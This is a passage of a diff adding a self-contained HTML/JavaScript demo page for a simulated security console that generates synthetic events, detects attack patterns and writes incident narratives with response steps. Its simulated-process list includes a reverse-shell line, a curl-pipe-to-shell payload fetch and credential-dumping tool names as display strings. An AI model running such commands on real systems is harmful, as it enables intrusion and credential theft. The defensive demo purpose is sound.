@@ -1,0 +1,813 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<title>SafeGuard AI — Security Console (Demo)</title>
+<style>
+  :root {
+    --surface: #0b0b0b; --panel: #191919; --panel2: #232323;
+    --hairline: #303030; --baseline: #474747;
+    --ink: #efefef; --inksec: #9c9c9c;
+    --blue: #338ced; --orange: #e76624; --aqua: #00a888; --yellow: #d28e05;
+    --good: #0aac23; --warning: #fbb315; --serious: #f18a59; --critical: #dc3c3d;
+  }
+  * { box-sizing: border-box; }
+  body {
+    margin: 0; background: var(--surface); color: var(--ink);
+    font-family: system-ui, -apple-system, "Segoe UI", sans-serif;
+  }
+  a { color: inherit; }
+  ::-webkit-scrollbar { width: 8px; height: 8px; }
+  ::-webkit-scrollbar-thumb { background: var(--hairline); border-radius: 4px; }
+
+  header {
+    display: flex; align-items: center; justify-content: space-between;
+    padding: 16px 24px; border-bottom: 1px solid rgba(255,255,255,0.1); background: var(--panel);
+  }
+  .brand { display: flex; align-items: center; gap: 12px; }
+  .logo {
+    width: 36px; height: 36px; border-radius: 8px; background: var(--blue);
+    display: flex; align-items: center; justify-content: center; font-weight: 700; color: var(--surface);
+  }
+  .brand h1 { font-size: 17px; margin: 0; line-height: 1.2; }
+  .brand p { font-size: 12px; color: var(--inksec); margin: 0; line-height: 1.2; }
+  .about-btn {
+    margin-left: 4px; width: 20px; height: 20px; border-radius: 50%; border: 1px solid rgba(255,255,255,0.2);
+    background: none; color: var(--inksec); font-size: 11px; cursor: pointer; line-height: 1;
+  }
+  .about-btn:hover { color: var(--ink); border-color: rgba(255,255,255,0.4); }
+  .live { display: flex; align-items: center; gap: 8px; font-size: 13px; color: var(--inksec); }
+  .dot { width: 8px; height: 8px; border-radius: 50%; background: var(--good); animation: pulse 1.6s ease-in-out infinite; }
+  @keyframes pulse { 0%,100% { opacity: 1; } 50% { opacity: .35; } }
+
+  main { max-width: 1400px; margin: 0 auto; padding: 24px; display: flex; flex-direction: column; gap: 24px; }
+
+  .tiles { display: flex; flex-wrap: wrap; gap: 12px; }
+  .tile { background: var(--panel); border: 1px solid rgba(255,255,255,0.1); border-radius: 12px; padding: 16px 20px; flex: 1; min-width: 160px; }
+  .tile .label { font-size: 12px; color: var(--inksec); margin-bottom: 4px; }
+  .tile .value { font-size: 30px; font-weight: 600; }
+  .tile .sub { font-size: 11px; color: var(--inksec); margin-top: 4px; }
+
+  .card { background: var(--panel); border: 1px solid rgba(255,255,255,0.1); border-radius: 12px; padding: 16px; }
+  .card-title { font-size: 14px; font-weight: 500; margin-bottom: 10px; display: flex; align-items: center; justify-content: space-between; }
+  .card-title .count { font-size: 12px; color: var(--inksec); font-weight: 400; }
+
+  .charts-row { display: flex; flex-wrap: wrap; gap: 16px; }
+  .charts-row .card { flex: 1; min-width: 280px; }
+
+  .bar-row { display: flex; align-items: center; gap: 8px; margin: 8px 0; font-size: 12px; }
+  .bar-row .bar-label { width: 72px; color: var(--inksec); flex-shrink: 0; }
+  .bar-track { flex: 1; height: 16px; background: var(--panel2); border-radius: 4px; overflow: hidden; }
+  .bar-fill { height: 100%; border-radius: 4px; transition: width 0.4s ease; }
+  .bar-row .bar-count { width: 24px; text-align: right; color: var(--inksec); flex-shrink: 0; }
+
+  .sparkline-wrap { height: 120px; display: flex; align-items: flex-end; gap: 3px; }
+  .spark-bar { flex: 1; background: var(--blue); border-radius: 3px 3px 0 0; min-height: 2px; }
+
+  .grid2 { display: grid; grid-template-columns: 1fr 1fr; gap: 16px; min-height: 480px; }
+  @media (max-width: 900px) { .grid2 { grid-template-columns: 1fr; } }
+
+  .scroll-card { display: flex; flex-direction: column; height: 100%; padding: 0; overflow: hidden; }
+  .scroll-card .card-title { padding: 14px 16px; margin: 0; border-bottom: 1px solid rgba(255,255,255,0.1); }
+  .scroll-list { flex: 1; overflow-y: auto; }
+  .scroll-list::-webkit-scrollbar { width: 8px; }
+
+  .event-row { padding: 8px 16px; font-size: 12px; display: flex; gap: 8px; border-bottom: 1px solid rgba(255,255,255,0.05); animation: slidein .25s ease-out; }
+  @keyframes slidein { from { opacity: 0; transform: translateY(-4px); } to { opacity: 1; transform: translateY(0); } }
+  .event-dot { margin-top: 3px; width: 8px; height: 8px; border-radius: 50%; flex-shrink: 0; }
+  .event-msg { color: var(--ink); }
+  .event-msg.alert { color: var(--serious); }
+  .event-meta { color: var(--inksec); margin-top: 2px; }
+  .empty { padding: 24px 16px; text-align: center; color: var(--inksec); font-size: 12px; }
+
+  .inc-row { width: 100%; text-align: left; padding: 12px 16px; border: none; background: none; color: var(--ink);
+    border-bottom: 1px solid rgba(255,255,255,0.05); cursor: pointer; font-family: inherit; display: block; }
+  .inc-row:hover { background: var(--panel2); }
+  .inc-row.resolved { opacity: 0.5; }
+  .inc-top { display: flex; align-items: center; justify-content: space-between; margin-bottom: 4px; }
+  .badge { display: inline-flex; align-items: center; gap: 4px; font-size: 11px; font-weight: 500; padding: 2px 8px; border-radius: 999px; }
+  .status-tag { font-size: 11px; font-weight: 500; }
+  .inc-title { font-size: 13px; line-height: 1.3; }
+  .inc-sub { font-size: 11px; color: var(--inksec); margin-top: 2px; }
+
+  .endpoints { display: flex; flex-wrap: wrap; gap: 8px; }
+  .pill { display: flex; align-items: center; gap: 6px; background: var(--panel2); border: 1px solid rgba(255,255,255,0.1);
+    border-radius: 999px; padding: 4px 6px 4px 10px; font-size: 12px; }
+  .pill-dot { width: 8px; height: 8px; border-radius: 50%; }
+  .pill .sec { color: var(--inksec); }
+  .pill-crit { font-size: 10px; padding: 1px 6px; border-radius: 999px; }
+  .pill-x { background: none; border: none; color: var(--inksec); cursor: pointer; font-size: 13px; padding: 0 2px; }
+  .pill-x:hover { color: var(--critical); }
+  .add-btn { padding: 6px 12px; font-size: 12px; border-radius: 6px; border: none; background: var(--blue); color: var(--surface); font-weight: 500; cursor: pointer; }
+  .add-btn:hover { opacity: 0.9; }
+
+  .modal-backdrop { position: fixed; inset: 0; background: rgba(0,0,0,0.6); display: flex; align-items: center; justify-content: center; z-index: 50; }
+  .modal-backdrop.side { justify-content: flex-end; }
+  .modal { background: var(--panel); border: 1px solid rgba(255,255,255,0.1); border-radius: 12px; padding: 24px; width: 100%; max-width: 480px; max-height: 90vh; overflow-y: auto; }
+  .modal.drawer { border-radius: 0; border-left: 1px solid rgba(255,255,255,0.1); max-width: 480px; height: 100%; max-height: 100%; }
+  .modal-head { display: flex; align-items: flex-start; justify-content: space-between; margin-bottom: 12px; }
+  .close-x { background: none; border: none; color: var(--inksec); font-size: 22px; line-height: 1; cursor: pointer; }
+  .close-x:hover { color: var(--ink); }
+  .field { margin-bottom: 12px; }
+  .field label { display: block; font-size: 11px; color: var(--inksec); margin-bottom: 4px; }
+  .field input, .field select {
+    width: 100%; background: var(--panel2); border: 1px solid rgba(255,255,255,0.1); border-radius: 6px;
+    padding: 7px 10px; font-size: 13px; color: var(--ink); outline: none; font-family: inherit;
+  }
+  .field input:focus, .field select:focus { border-color: var(--blue); }
+  .field-row { display: grid; grid-template-columns: 1fr 1fr; gap: 12px; }
+  .modal-actions { display: flex; justify-content: flex-end; gap: 8px; margin-top: 16px; }
+  .btn-secondary { padding: 7px 14px; font-size: 12px; border-radius: 6px; border: 1px solid rgba(255,255,255,0.1); background: none; color: var(--ink); cursor: pointer; }
+  .btn-secondary:hover { border-color: rgba(255,255,255,0.3); }
+  .btn-primary { padding: 7px 14px; font-size: 12px; border-radius: 6px; border: none; background: var(--blue); color: var(--surface); font-weight: 500; cursor: pointer; }
+  .btn-primary:hover { opacity: 0.9; }
+  .btn-good { background: var(--good); color: var(--surface); }
+  .err-text { color: var(--critical); font-size: 12px; margin: 4px 0 0; }
+
+  .detail-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 10px; font-size: 12px; color: var(--inksec); margin-bottom: 16px; }
+  .detail-grid .full { grid-column: 1 / -1; }
+  .detail-grid .v { color: var(--ink); }
+  .section-label { font-size: 11px; font-weight: 600; text-transform: uppercase; letter-spacing: 0.03em; color: var(--inksec); margin-bottom: 6px; }
+  .narrative-box { font-size: 13px; line-height: 1.6; background: var(--panel2); border: 1px solid rgba(255,255,255,0.1); border-radius: 8px; padding: 12px; }
+  .sim-note { font-size: 10px; color: var(--inksec); font-style: italic; margin-top: 4px; }
+  .actions-list { font-size: 13px; padding: 0; margin: 0; list-style: none; }
+  .actions-list li { display: flex; gap: 8px; margin-bottom: 6px; }
+  .actions-list .arrow { color: var(--blue); }
+
+  footer { font-size: 11px; color: var(--inksec); text-align: center; padding-bottom: 20px; }
+  .about-desc { font-size: 14px; line-height: 1.6; margin-bottom: 12px; }
+  .about-disclaimer { font-size: 12px; color: var(--inksec); line-height: 1.5; background: var(--panel2); border: 1px solid rgba(255,255,255,0.1); border-radius: 8px; padding: 12px; }
+</style>
+</head>
+<body>
+
+<header>
+  <div class="brand">
+    <div class="logo">SG</div>
+    <div>
+      <h1>SafeGuard AI</h1>
+      <p>Detect. Investigate. Prevent. Protect.</p>
+    </div>
+    <button class="about-btn" id="aboutBtn" title="About SafeGuard AI">i</button>
+  </div>
+  <div class="live"><span class="dot"></span><span>Live simulation running</span></div>
+</header>
+
+<main>
+  <div class="tiles" id="tiles"></div>
+
+  <div class="card">
+    <div class="card-title">
+      <span>Protected Endpoints <span class="count" id="epCount"></span></span>
+      <button class="add-btn" id="addEpBtn">+ Add Endpoint</button>
+    </div>
+    <div class="endpoints" id="endpoints"></div>
+  </div>
+
+  <div class="charts-row">
+    <div class="card">
+      <div class="card-title">Incidents detected over time</div>
+      <div class="sparkline-wrap" id="sparkline"></div>
+    </div>
+    <div class="card">
+      <div class="card-title">Open incidents by severity</div>
+      <div id="sevChart"></div>
+    </div>
+    <div class="card">
+      <div class="card-title">Protected assets by platform</div>
+      <div id="platChart"></div>
+    </div>
+  </div>
+
+  <div class="grid2">
+    <div class="card scroll-card">
+      <div class="card-title">Live telemetry feed <span class="count" id="evCount"></span></div>
+      <div class="scroll-list" id="eventFeed"></div>
+    </div>
+    <div class="card scroll-card">
+      <div class="card-title">Incidents <span class="count" id="incCount"></span></div>
+      <div class="scroll-list" id="incidentList"></div>
+    </div>
+  </div>
+
+  <footer>
+    SafeGuard AI is a proposed-product demo. All telemetry, incidents and investigation narratives on this page
+    are synthetically generated in your browser for demonstration — no real systems are being monitored.
+  </footer>
+</main>
+
+<div id="modalRoot"></div>
+
+<script>
+(function () {
+  "use strict";
+
+  // ===================== Theme =====================
+  var CATEGORICAL = { windows: '#338ced', linux: '#e76624', server: '#00a888', cloud: '#d28e05' };
+  var STATUS = { low: '#0aac23', medium: '#fbb315', high: '#f18a59', critical: '#dc3c3d' };
+  var SEVERITY_LABEL = { low: 'Low', medium: 'Medium', high: 'High', critical: 'Critical' };
+  var PLATFORM_LABEL = { windows: 'Windows', linux: 'Linux', server: 'Servers', cloud: 'Cloud' };
+  var SEVERITY_ICON = { low: '●', medium: '▲', high: '▲', critical: '⛔' };
+  var SEVERITY_ORDER = { critical: 0, high: 1, medium: 2, low: 3 };
+
+  // ===================== Seed data =====================
+  var ASSETS = [
+    { id: 'a1', hostname: 'BANK-DC01', platform: 'windows', role: 'Domain Controller', sector: 'Banking', criticality: 'critical', ip: '10.12.0.10' },
+    { id: 'a2', hostname: 'BANK-WKS-14', platform: 'windows', role: 'Teller Workstation', sector: 'Banking', criticality: 'medium', ip: '10.12.4.14' },
+    { id: 'a3', hostname: 'HOSP-EHR-02', platform: 'windows', role: 'EHR Application Server', sector: 'Healthcare', criticality: 'critical', ip: '10.20.1.2' },
+    { id: 'a4', hostname: 'hosp-linux-db01', platform: 'linux', role: 'Patient Records DB', sector: 'Healthcare', criticality: 'critical', ip: '10.20.2.7' },
+    { id: 'a5', hostname: 'gov-fileserver', platform: 'linux', role: 'File Server', sector: 'Government', criticality: 'high', ip: '10.30.0.5' },
+    { id: 'a6', hostname: 'gov-webapp01', platform: 'linux', role: 'Public Web App', sector: 'Government', criticality: 'high', ip: '10.30.1.9' },
+    { id: 'a7', hostname: 'srv-prod-api03', platform: 'server', role: 'Production API Server', sector: 'Enterprise', criticality: 'high', ip: '10.40.3.3' },
+    { id: 'a8', hostname: 'srv-vmhost-02', platform: 'server', role: 'Virtualization Host', sector: 'Enterprise', criticality: 'high', ip: '10.40.0.2' },
+    { id: 'a9', hostname: 'aws-prod-s3gw', platform: 'cloud', role: 'AWS Storage Gateway', sector: 'Enterprise', criticality: 'medium', ip: '34.228.11.5' },
+    { id: 'a10', hostname: 'azure-vm-finance01', platform: 'cloud', role: 'Azure Finance VM', sector: 'Banking', criticality: 'high', ip: '20.112.4.18' },
+    { id: 'a11', hostname: 'BANK-WKS-27', platform: 'windows', role: 'Loan Officer Workstation', sector: 'Banking', criticality: 'medium', ip: '10.12.4.27' },
+    { id: 'a12', hostname: 'hosp-linux-web01', platform: 'linux', role: 'Patient Portal Web Server', sector: 'Healthcare', criticality: 'high', ip: '10.20.3.1' },
+  ];
+  var USERS = ['j.martinez', 'a.chen', 'r.okafor', 's.patel', 'l.ivanova', 'service-backup', 'm.nguyen', 'admin', 'k.schmidt', 'd.osei'];
+  var EXTERNAL_IPS_BENIGN = ['142.250.72.14', '151.101.1.69', '104.16.85.20', '13.107.42.14'];
+  var EXTERNAL_IPS_SUSPICIOUS = ['185.220.101.47', '45.155.205.233', '194.26.29.156', '91.242.217.100'];
+  var COUNTRIES_SUSPICIOUS = ['RU', 'KP', 'IR', 'XX'];
+  var PLATFORMS = ['windows', 'linux', 'server', 'cloud'];
+  var PROCESS_NAMES_BENIGN = {
+    windows: ['explorer.exe', 'outlook.exe', 'chrome.exe', 'teams.exe', 'svchost.exe', 'excel.exe'],
+    linux: ['sshd', 'nginx', 'cron', 'bash', 'systemd', 'python3'],
+    server: ['dockerd', 'kube-proxy', 'postgres', 'java', 'nginx'],
+    cloud: ['lambda-runtime', 's3-sync', 'cloudwatch-agent', 'node'],
+  };
+
+  // ===================== State =====================
+  var EVENTS = [];
+  var INCIDENTS = [];
+  var MAX_EVENTS = 500;
+  var eventSeq = 1, incidentSeq = 1, assetSeq = ASSETS.length + 1;
+  var recentlyAlerted = {};
+  var WINDOW_MS = 5 * 60 * 1000;
+
+  function now() { return Date.now(); }
+  function pick(arr) { return arr[Math.floor(Math.random() * arr.length)]; }
+  function esc(s) { var d = document.createElement('div'); d.textContent = String(s); return d.innerHTML; }
+  function assetOf(id) { for (var i = 0; i < ASSETS.length; i++) if (ASSETS[i].id === id) return ASSETS[i]; return null; }
+  function assetName(id) { var a = assetOf(id); return a ? a.hostname : id; }
+  function assetByPlatform(p) { var pool = ASSETS.filter(function (a) { return a.platform === p; }); return pick(pool.length ? pool : ASSETS); }
+  function windowEvents(pred) {
+    var cutoff = now() - WINDOW_MS;
+    return EVENTS.filter(function (e) { return e.ts >= cutoff && pred(e); });
+  }
+  function debounced(key, ms) {
+    ms = ms || 60000;
+    var last = recentlyAlerted[key], t = now();
+    if (last && t - last < ms) return true;
+    recentlyAlerted[key] = t;
+    return false;
+  }
+
+  // ===================== Event generation =====================
+  function benignEvent() {
+    var asset = pick(ASSETS);
+    var kind = pick(['login_success', 'process_start', 'network_connection', 'file_access']);
+    var user = pick(USERS);
+    if (kind === 'login_success') {
+      return { type: 'login_success', assetId: asset.id, user: user, ip: asset.ip, severity: 'info',
+        message: user + ' authenticated successfully on ' + asset.hostname };
+    }
+    if (kind === 'process_start') {
+      var proc = pick(PROCESS_NAMES_BENIGN[asset.platform]);
+      return { type: 'process_start', assetId: asset.id, user: user, process: proc, severity: 'info',
+        message: 'Process ' + proc + ' started on ' + asset.hostname + ' by ' + user };
+    }
+    if (kind === 'network_connection') {
+      var dest = pick(EXTERNAL_IPS_BENIGN);
+      return { type: 'network_connection', assetId: asset.id, user: user, destIp: dest, bytes: Math.floor(Math.random() * 50000),
+        severity: 'info', message: 'Outbound connection from ' + asset.hostname + ' to ' + dest };
+    }
+    return { type: 'file_access', assetId: asset.id, user: user, count: 1, severity: 'info',
+      message: user + ' accessed files on ' + asset.hostname };
+  }
+
+  function pushEvent(partial) {
+    var ev = Object.assign({ id: 'e' + (eventSeq++), ts: now() }, partial);
+    EVENTS.push(ev);
+    if (EVENTS.length > MAX_EVENTS) EVENTS.shift();
+    renderEventRow(ev);
+    runDetection(ev);
+    return ev;
+  }
+
+  // ----- attack scenarios -----
+  function scenarioBruteForce() {
+    var asset = assetByPlatform(pick(['windows', 'linux', 'cloud']));
+    var user = pick(USERS), attackerIp = pick(EXTERNAL_IPS_SUSPICIOUS);
+    var campaign = 'c' + eventSeq + '-bruteforce';
+    var steps = [], failCount = 6 + Math.floor(Math.random() * 5);
+    for (var i = 0; i < failCount; i++) (function (i) {
+      steps.push({ delayMs: i * 400, build: function () { return {
+        type: 'login_failed', assetId: asset.id, user: user, ip: attackerIp, campaign: campaign, severity: 'low',
+        message: 'Failed login attempt for ' + user + ' on ' + asset.hostname + ' from ' + attackerIp }; } });
+    })(i);
+    steps.push({ delayMs: failCount * 400 + 500, build: function () { return {
+      type: 'login_success', assetId: asset.id, user: user, ip: attackerIp, campaign: campaign, severity: 'medium',
+      message: 'Login succeeded for ' + user + ' on ' + asset.hostname + ' from ' + attackerIp + ' after repeated failures' }; } });
+    return steps;
+  }
+  function scenarioSuspiciousProcess() {
+    var asset = assetByPlatform(pick(['windows', 'linux']));
+    var user = pick(USERS), campaign = 'c' + eventSeq + '-tooling';
+    var proc = asset.platform === 'windows'
+      ? pick(['mimikatz.exe', 'powershell.exe -enc JAB...', 'procdump64.exe lsass.exe'])
+      : pick(['nc -e /bin/bash 45.155.205.233 4444', 'curl http://185.220.101.47/payload.sh | sh', '/tmp/.hidden/xmrig']);
+    return [{ delayMs: 0, build: function () { return {
+      type: 'process_start', assetId: asset.id, user: user, process: proc, campaign: campaign, severity: 'high',
+      message: 'Suspicious process executed on ' + asset.hostname + ': ' + proc }; } }];
+  }
+  function scenarioExfiltration() {
+    var asset = assetByPlatform(pick(['server', 'cloud', 'linux']));
+    var user = pick(USERS), dest = pick(EXTERNAL_IPS_SUSPICIOUS);
+    var bytes = 400000000 + Math.floor(Math.random() * 900000000);
+    var campaign = 'c' + eventSeq + '-exfil';
+    return [{ delayMs: 0, build: function () { return {
+      type: 'network_connection', assetId: asset.id, user: user, destIp: dest, bytes: bytes, campaign: campaign, severity: 'high',
+      message: 'Large outbound transfer (' + (bytes / 1e6).toFixed(0) + ' MB) from ' + asset.hostname + ' to ' + dest }; } }];
+  }
+  function scenarioMassFileOps() {
+    var asset = assetByPlatform(pick(['server', 'linux', 'windows']));
+    var user = pick(USERS.concat(['SYSTEM'])), campaign = 'c' + eventSeq + '-massfile';
+    var steps = [];
+    for (var i = 0; i < 5; i++) (function (i) {
+      steps.push({ delayMs: i * 300, build: function () { return {
+        type: 'file_access', assetId: asset.id, user: user, count: 200 + Math.floor(Math.random() * 300),
+        campaign: campaign, severity: 'high',
+        message: 'Mass file modification burst detected on ' + asset.hostname + ' (' + user + ')' }; } });
+    })(i);
+    return steps;
+  }
+  function scenarioC2Beacon() {
+    var asset = assetByPlatform(pick(['windows', 'linux', 'server']));
+    var user = pick(USERS), dest = pick(EXTERNAL_IPS_SUSPICIOUS), campaign = 'c' + eventSeq + '-c2';
+    var steps = [];
+    for (var i = 0; i < 3; i++) (function (i) {
+      steps.push({ delayMs: i * 600, build: function () { return {
+        type: 'network_connection', assetId: asset.id, user: user, destIp: dest, bytes: 2000 + Math.floor(Math.random() * 3000),
+        campaign: campaign, severity: 'medium',
+        message: 'Periodic beacon-like connection from ' + asset.hostname + ' to ' + dest }; } });
+    })(i);
+    return steps;
+  }
+  function scenarioPrivilegeEscalation() {
+    var asset = assetByPlatform(pick(['windows', 'linux']));
+    var user = pick(USERS), campaign = 'c' + eventSeq + '-privesc';
+    return [{ delayMs: 0, build: function () { return {
+      type: 'privilege_change', assetId: asset.id, user: user, campaign: campaign, severity: 'high',
+      message: user + ' was added to local administrators group on ' + asset.hostname }; } }];
+  }
+  function scenarioImpossibleTravel() {
+    var asset = assetByPlatform(pick(['cloud', 'windows']));
+    var user = pick(USERS), ip1 = asset.ip, ip2 = pick(EXTERNAL_IPS_SUSPICIOUS), campaign = 'c' + eventSeq + '-travel';
+    return [
+      { delayMs: 0, build: function () { return {
+        type: 'login_success', assetId: asset.id, user: user, ip: ip1, geo: 'US', campaign: campaign, severity: 'info',
+        message: user + ' logged in from US (' + ip1 + ')' }; } },
+      { delayMs: 1200, build: function () { return {
+        type: 'login_success', assetId: asset.id, user: user, ip: ip2, geo: pick(COUNTRIES_SUSPICIOUS), campaign: campaign, severity: 'medium',
+        message: user + ' logged in from a different region (' + ip2 + ') 20 minutes later' }; } },
+    ];
+  }
+  var SCENARIOS = [scenarioBruteForce, scenarioSuspiciousProcess, scenarioExfiltration,
+    scenarioMassFileOps, scenarioC2Beacon, scenarioPrivilegeEscalation, scenarioImpossibleTravel];
+  function runScenario() {
+    var steps = pick(SCENARIOS)();
+    steps.forEach(function (step) { setTimeout(function () { pushEvent(step.build()); }, step.delayMs); });
+  }
+
+  // ===================== Detection engine =====================
+  function createIncident(o) {
+    var inc = {
+      id: 'inc' + (incidentSeq++), type: o.type, severity: o.severity, title: o.title,
+      assetId: o.assetId, assetName: assetName(o.assetId), user: o.user, status: 'open',
+      createdAt: now(), updatedAt: now(), mitre: o.mitre,
+      relatedEventIds: o.relatedEvents.map(function (e) { return e.id; }),
+      narrative: o.narrative, recommendedActions: o.actions,
+    };
+    INCIDENTS.unshift(inc);
+    renderIncidentList();
+    renderTiles();
+    return inc;
+  }
+
+  function runDetection(ev) {
+    if (ev.type === 'login_success' && ev.campaign) {
+      var fails = windowEvents(function (e) { return e.type === 'login_failed' && e.assetId === ev.assetId && e.user === ev.user; });
+      if (fails.length >= 4) {
+        var key = 'bruteforce:' + ev.assetId + ':' + ev.user;
+        if (!debounced(key)) {
+          var asset = assetOf(ev.assetId);
+          createIncident({ type: 'credential_compromise', severity: 'high',
+            title: 'Brute-force login followed by successful authentication',
+            assetId: ev.assetId, user: ev.user, relatedEvents: fails.concat([ev]),
+            mitre: 'Credential Access (T1110 - Brute Force)',
+            narrative: 'SafeGuard detected ' + fails.length + ' failed authentication attempts against ' + asset.hostname +
+              ' (' + asset.sector + ') targeting account "' + ev.user + '" within a 5-minute window, originating from ' + ev.ip +
+              '. This was immediately followed by a successful login using the same credentials and source address. ' +
+              'The pattern is consistent with a password-guessing or credential-stuffing attack that succeeded. Given ' +
+              asset.hostname + '\'s "' + asset.criticality + '" criticality rating, this account should be treated as compromised until verified otherwise.',
+            actions: ['Force an immediate password reset for "' + ev.user + '" and invalidate existing sessions',
+              'Block source address ' + ev.ip + ' at the perimeter firewall',
+              'Enable or enforce MFA for this account if not already required',
+              'Review ' + asset.hostname + ' for subsequent lateral-movement activity'] });
+        }
+      }
+    }
+    if (ev.type === 'process_start' && ev.severity === 'high') {
+      var key2 = 'proc:' + ev.assetId + ':' + ev.process;
+      if (!debounced(key2)) {
+        var asset2 = assetOf(ev.assetId);
+        createIncident({ type: 'malicious_tooling', severity: 'critical',
+          title: 'Known attack tooling executed on ' + asset2.hostname,
+          assetId: ev.assetId, user: ev.user, relatedEvents: [ev],
+          mitre: 'Execution / Credential Access (T1059, T1003)',
+          narrative: 'SafeGuard\'s process-monitoring sensor flagged execution of "' + ev.process + '" on ' + asset2.hostname +
+            ' under user context "' + ev.user + '". This command pattern matches known post-exploitation or credential-dumping ' +
+            'tooling commonly used after initial access. On a ' + asset2.criticality + '-criticality ' + asset2.sector +
+            ' asset, this warrants immediate isolation pending investigation.',
+          actions: ['Isolate ' + asset2.hostname + ' from the network immediately',
+            'Terminate the offending process and preserve a memory/disk snapshot for forensics',
+            'Rotate credentials for any accounts active on this host in the last 24 hours',
+            'Search the fleet for the same process hash or command line'] });
+      }
+    }
+    if (ev.type === 'network_connection' && EXTERNAL_IPS_SUSPICIOUS.indexOf(ev.destIp) !== -1 && ev.bytes > 100000000) {
+      var key3 = 'exfil:' + ev.assetId;
+      if (!debounced(key3)) {
+        var asset3 = assetOf(ev.assetId);
+        createIncident({ type: 'data_exfiltration', severity: 'critical',
+          title: 'Possible data exfiltration from ' + asset3.hostname,
+          assetId: ev.assetId, user: ev.user, relatedEvents: [ev],
+          mitre: 'Exfiltration (T1041)',
+          narrative: asset3.hostname + ' sent an unusually large outbound transfer (' + (ev.bytes / 1e6).toFixed(0) + ' MB) to ' +
+            ev.destIp + ', an address associated with suspicious infrastructure in SafeGuard\'s threat intelligence feed. The ' +
+            'destination and volume are inconsistent with this asset\'s normal traffic baseline. Combined with its role as "' +
+            asset3.role + '" in ' + asset3.sector + ', this is treated as likely data exfiltration.',
+          actions: ['Block outbound traffic to ' + ev.destIp + ' at the firewall/proxy',
+            'Identify which files or datasets were accessed prior to the transfer',
+            'Notify the data owner and compliance/legal per incident response policy',
+            'Capture full packet logs for this session if still available'] });
+      }
+    }
+    if (ev.type === 'file_access' && ev.severity === 'high') {
+      var bursts = windowEvents(function (e) { return e.type === 'file_access' && e.assetId === ev.assetId && e.campaign === ev.campaign; });
+      var totalFiles = bursts.reduce(function (s, e) { return s + (e.count || 0); }, 0);
+      if (totalFiles > 600) {
+        var key4 = 'massfile:' + ev.assetId + ':' + ev.campaign;
+        if (!debounced(key4)) {
+          var asset4 = assetOf(ev.assetId);
+          createIncident({ type: 'ransomware_activity', severity: 'critical',
+            title: 'Mass file modification consistent with ransomware on ' + asset4.hostname,
+            assetId: ev.assetId, user: ev.user, relatedEvents: bursts,
+            mitre: 'Impact (T1486 - Data Encrypted for Impact)',
+            narrative: 'SafeGuard observed ' + totalFiles + '+ file modifications on ' + asset4.hostname + ' within seconds, under ' +
+              'account "' + ev.user + '". The rate and volume far exceed normal user or service behavior and match the signature ' +
+              'of mass file encryption used by ransomware. Given this is a ' + asset4.criticality + '-criticality ' + asset4.sector +
+              ' asset, immediate containment is recommended.',
+            actions: ['Isolate ' + asset4.hostname + ' from the network and shared storage immediately',
+              'Suspend account "' + ev.user + '" pending investigation',
+              'Check backups\' integrity and recency before any recovery action',
+              'Do not power off the host — preserve volatile memory for forensics'] });
+        }
+      }
+    }
+    if (ev.type === 'network_connection' && EXTERNAL_IPS_SUSPICIOUS.indexOf(ev.destIp) !== -1 && ev.campaign) {
+      var beacons = windowEvents(function (e) { return e.type === 'network_connection' && e.assetId === ev.assetId && e.destIp === ev.destIp; });
+      if (beacons.length >= 3) {
+        var key5 = 'c2:' + ev.assetId + ':' + ev.destIp;
+        if (!debounced(key5)) {
+          var asset5 = assetOf(ev.assetId);
+          createIncident({ type: 'c2_communication', severity: 'high',
+            title: 'Possible command-and-control beaconing from ' + asset5.hostname,
+            assetId: ev.assetId, user: ev.user, relatedEvents: beacons,
+            mitre: 'Command and Control (T1071)',
+            narrative: asset5.hostname + ' made ' + beacons.length + ' periodic connections to ' + ev.destIp + ' at regular short ' +
+              'intervals, a pattern typical of malware beaconing to a command-and-control server rather than normal application ' +
+              'traffic. The destination appears on SafeGuard\'s suspicious-infrastructure list.',
+            actions: ['Block ' + ev.destIp + ' at the network boundary',
+              'Scan ' + asset5.hostname + ' for persistence mechanisms and unauthorized scheduled tasks',
+              'Review DNS logs for related domains',
+              'Check other hosts for connections to the same destination'] });
+        }
+      }
+    }
+    if (ev.type === 'privilege_change') {
+      var key6 = 'privesc:' + ev.assetId + ':' + ev.user;
+      if (!debounced(key6)) {
+        var asset6 = assetOf(ev.assetId);
+        createIncident({ type: 'privilege_escalation', severity: 'high',
+          title: 'Unexpected privilege escalation on ' + asset6.hostname,
+          assetId: ev.assetId, user: ev.user, relatedEvents: [ev],
+          mitre: 'Privilege Escalation (T1078)',
+          narrative: 'Account "' + ev.user + '" was granted local administrator rights on ' + asset6.hostname + '. SafeGuard did ' +
+            'not find a corresponding change-management ticket for this action, which is unusual for a ' + asset6.sector +
+            ' asset of "' + asset6.criticality + '" criticality. This may indicate an attacker consolidating access after initial compromise.',
+          actions: ['Verify whether this change was authorized via change management',
+            'If unauthorized, revert the privilege change immediately',
+            'Review ' + ev.user + '\'s recent activity for other anomalies',
+            'Audit the admin group on ' + asset6.hostname + ' for other unexpected members'] });
+      }
+    }
+    if (ev.type === 'login_success' && ev.geo && COUNTRIES_SUSPICIOUS.indexOf(ev.geo) !== -1) {
+      var sameUserLogins = windowEvents(function (e) { return e.type === 'login_success' && e.user === ev.user && e.geo && e.geo !== ev.geo; });
+      if (sameUserLogins.length >= 1) {
+        var key7 = 'travel:' + ev.user;
+        if (!debounced(key7)) {
+          createIncident({ type: 'impossible_travel', severity: 'medium',
+            title: 'Impossible travel detected for account ' + ev.user,
+            assetId: ev.assetId, user: ev.user, relatedEvents: sameUserLogins.concat([ev]),
+            mitre: 'Initial Access (T1078 - Valid Accounts)',
+            narrative: 'Account "' + ev.user + '" authenticated successfully from two geographically distant locations within a ' +
+              'short time window, most recently from ' + ev.ip + ' (region: ' + ev.geo + '). Physical travel between these ' +
+              'locations in that timeframe is not plausible, suggesting the credentials may be in use by someone other than the legitimate owner.',
+            actions: ['Challenge the active session with step-up MFA',
+              'Contact "' + ev.user + '" out-of-band to confirm recent login activity',
+              'Revoke active sessions if the user cannot confirm the travel',
+              'Review this account\'s access logs for the past 7 days'] });
+        }
+      }
+    }
+  }
+
+  // ===================== Asset management =====================
+  function addAsset(o) {
+    var id = 'a' + (assetSeq++);
+    var asset = {
+      id: id, hostname: o.hostname.trim(),
+      platform: PLATFORMS.indexOf(o.platform) !== -1 ? o.platform : 'server',
+      role: (o.role || 'Custom Endpoint').trim() || 'Custom Endpoint',
